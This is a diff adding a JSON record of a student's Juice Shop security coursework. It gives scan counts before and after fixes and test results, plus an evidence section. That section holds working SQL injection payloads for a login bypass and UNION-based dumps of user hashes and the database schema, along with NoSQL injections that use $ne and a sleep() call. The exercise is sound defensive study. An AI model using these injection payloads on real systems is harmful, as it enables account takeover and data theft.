@@ -1,0 +1,56 @@
+{
+  "student_full": "Грищенко Олена Вікторівна",
+  "student_short": "Грищенко О. В.",
+  "group": "ІП-35",
+  "github_user": "Tipsi1Tip",
+  "repo_url": "https://github.com/Tipsi1Tip/rgr-juiceshop",
+  "baseline_commit": "1b69137",
+  "submission_commit": "тег rgr-submission (гілка master)",
+  "submission_tag": "rgr-submission",
+  "juice_version": "20.4.0-SNAPSHOT",
+  "juice_commit": "c9f99228",
+  "vuln_image_digest": "bkimminich/juice-shop@sha256:adaf6a6ca50f772dff7d2fe56972c659e81a61e0dbbe607c2b39fefd436e6153",
+  "run_done": true,
+  "scan_before": {
+    "sast_std": 15,
+    "sast_v7_error": 5,
+    "sca_vuln": 0,
+    "secrets": 74,
+    "total": 94
+  },
+  "scan_after": {
+    "sast_std": 13,
+    "sast_v7_error": 0,
+    "sca_vuln": 0,
+    "secrets": 74,
+    "total": 87
+  },
+  "secrets_gitleaks": 69,
+  "secrets_trivy": 5,
+  "pytest_vuln": "5 failed, 3 passed",
+  "pytest_fixed": "8 passed",
+  "gate_before": "код 1 (5 знахідок ін'єкцій)",
+  "gate_after": "код 0 (пройдено)",
+  "evidence": {
+    "V1": {
+      "req": "POST /rest/user/login  body {\"email\":\"' OR 1=1--\",\"password\":\"RGR-marker\"}",
+      "resp": "HTTP 200  {\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1Qi...\"}}  (токен адміністратора admin@juice-sh.op)"
+    },
+    "V2": {
+      "req": "GET /rest/products/search?q=qwert')) UNION SELECT id, email, password, '4','5','6','7','8','9','10' FROM Users--",
+      "resp": "HTTP 200  data:[{\"name\":\"admin@juice-sh.op\",\"description\":\"0192023a7bbd73250516f069df18b500\", ...}]  (email і MD5-хеші паролів усіх користувачів)"
+    },
+    "V3": {
+      "req": "GET /rest/products/search?q=qwert')) UNION SELECT sql, '2',...,'10' FROM sqlite_master--",
+      "resp": "HTTP 200  data:[... {\"id\":\"CREATE TABLE `Addresses` (`UserId` ... )\"}, ...]  (повна схема БД)"
+    },
+    "V5": {
+      "req": "PATCH /rest/products/reviews  body {\"id\":{\"$ne\":-1},\"message\":\"RGR-NOSQL-MARKER\"}  (+ Bearer token)",
+      "resp": "HTTP 200  {\"modified\":29, ...}  (одним запитом змінено всі 29 відгуків)"
+    },
+    "V6": {
+      "req": "GET /rest/products/sleep(2000)/reviews",
+      "resp": "HTTP 200  {\"status\":\"success\",\"data\":[]}  (нечисловий JS-ідентифікатор прийнято у $where замість відмови 400)"
+    }
+  }
+}
